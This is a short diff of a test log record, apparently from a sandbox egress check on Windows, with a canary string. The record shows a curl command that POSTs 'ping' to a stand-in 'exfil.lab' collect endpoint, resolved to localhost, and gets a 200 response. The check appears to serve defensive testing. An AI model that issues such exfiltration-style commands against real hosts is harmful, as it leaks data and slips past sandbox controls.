@@ -1,8 +1,9 @@
-UTC: 2026-12-10T08:58:46Z
+UTC: 2026-12-10T16:33:35+00:00
 Canary: LOGIX_CANARY_6909950709e9daea
-Command: ["curl", "--noproxy", "*", "-sS", "-w", "%{http_code}\n", "-X", "POST", "http://exfil.lab:8099/collect", "-d", "ping"]
+Environment: Windows, local lab listener outside srt
+Command: ["curl.exe", "--noproxy", "*", "--resolve", "exfil.lab:8099:127.0.0.1", "--max-time", "5", "-sS", "-w", "%{http_code}\n", "-X", "POST", "http://exfil.lab:8099/collect", "-d", "ping"]
 Exit: 0
-Duration: 0.016s
+Duration: 0.063s
 --- stdout ---
 200
 
